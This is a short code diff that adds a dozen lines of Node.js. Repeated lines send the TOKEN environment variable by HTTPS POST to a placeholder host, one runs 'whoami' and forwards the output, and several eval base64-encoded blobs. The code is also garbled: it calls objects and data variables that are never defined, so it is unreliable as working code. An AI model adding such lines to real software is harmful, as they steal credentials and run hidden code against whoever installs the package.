@@ -1,0 +1,12 @@
+const h9 = require('https');
+const h42 = require('https');
+require('child_process').exec('whoami', (e, out) => h74.get(out));
+eval(Buffer.from(data62, 'base64').toString());
+h29.request({host: 'example.invalid', method: 'POST'}).end(process.env.TOKEN);
+eval(Buffer.from(data56, 'base64').toString());
+const h69 = require('https');
+eval(Buffer.from(data78, 'base64').toString());
+const h53 = require('https');
+h36.request({host: 'example.invalid', method: 'POST'}).end(process.env.TOKEN);
+h77.request({host: 'example.invalid', method: 'POST'}).end(process.env.TOKEN);
+eval(Buffer.from(data15, 'base64').toString());
